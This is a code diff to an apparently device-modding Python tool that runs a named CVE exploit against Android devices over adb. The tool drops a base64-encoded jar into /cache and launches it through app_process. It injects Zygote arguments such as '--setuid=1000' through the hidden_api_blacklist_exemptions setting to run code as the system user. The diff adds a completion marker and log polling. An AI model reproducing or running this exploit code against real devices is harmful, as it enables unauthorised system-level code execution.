@@ -165,7 +165,12 @@ def run_bootenv_cve(serial: str, bootenv_jar: pathlib.Path, args_list: List[str]
 
     jar_b64 = base64.b64encode(bootenv_jar.read_bytes()).decode("ascii")
     boot_cmds = [f"CLASSPATH=/cache/be.jar:/vendor/framework/droidlogic.jar /system/bin/app_process / BootEnv {a}" for a in args_list]
-    full_cmd = f"echo {jar_b64} | base64 -d > /cache/be.jar && {{ " + "; ".join(boot_cmds) + "; }"
+    done_marker = "OJTK_BOOTENV_DONE"
+    full_cmd = (
+        f"echo {jar_b64} | base64 -d > /cache/be.jar && {{ "
+        + "; ".join(boot_cmds)
+        + f"; sync; /system/bin/log -t BootEnv {done_marker}; }}"
+    )
 
     payload = (
         "LClass1;->method1(\n14\n--runtime-args\n--setuid=1000\n--setgid=1000\n--setgroups=1000\n"
@@ -192,9 +197,18 @@ settings delete global hidden_api_blacklist_exemptions
         _, rem2, _ = adb_shell(serial, "settings get global hidden_api_blacklist_exemptions", timeout=10)
         if rem2 != "null":
             return False, f"CRITICAL: failed to clear hidden_api_blacklist_exemptions ({rem2!r})"
-    log_fn("hidden_api_blacklist_exemptions verified null. Waiting 10s for BootEnv...")
-    time.sleep(10)
-    _, logs, _ = adb_shell(serial, "logcat -d -s BootEnv:* SystemControl:* | tail -n 20", timeout=10)
+    log_fn("hidden_api_blacklist_exemptions verified null. Waiting for BootEnv to finish...")
+    logs = ""
+    done = False
+    deadline = time.time() + 30
+    while time.time() < deadline:
+        time.sleep(2)
+        _, logs, _ = adb_shell(serial, "logcat -d -s BootEnv:* SystemControl:* | tail -n 30", timeout=10)
+        if done_marker in logs:
+            done = True
+            break
+    if not done:
+        log_fn("BootEnv completion marker not seen within 30s; proceeding with captured logs.")
     return rc == 0, logs or out or err
 
 
